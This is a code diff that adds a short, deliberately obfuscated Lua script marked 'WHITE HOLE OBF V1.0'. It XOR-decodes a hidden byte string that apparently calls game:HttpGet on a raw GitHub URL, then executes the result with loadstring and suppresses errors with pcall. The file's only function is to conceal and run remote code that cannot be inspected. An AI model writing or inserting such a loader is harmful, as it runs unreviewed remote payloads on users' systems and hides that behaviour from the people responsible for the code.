@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function _V272TV8U0()
+    local _Z264I0R5P = "\129\130\140\137\158\153\159\132\131\138\197\138\140\128\136\215\165\153\153\157\170\136\153\197\207\133\153\153\157\158\215\194\194\159\140\154\195\138\132\153\133\152\143\152\158\136\159\142\130\131\153\136\131\153\195\142\130\128\194\134\140\133\133\140\134\140\131\130\152\140\159\192\140\159\142\133\194\222\218\194\159\136\139\158\194\133\136\140\137\158\194\128\140\132\131\194\222\218\207\196\196\197\196"
+    local _4RM7V64RT = {}
+    
+    for _Z0QLZUTZ0 = 1, #_Z264I0R5P do
+        table.insert(_4RM7V64RT, string.char(bit32.bxor(_Z264I0R5P:byte(_Z0QLZUTZ0), 237)))
+    end
+    
+    local _R8UAJ6D8H = table.concat(_4RM7V64RT)
+    local _XMGH1FULM = (loadstring or load)
+    
+    if _XMGH1FULM then
+        local f = _XMGH1FULM(_R8UAJ6D8H)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+_V272TV8U0()
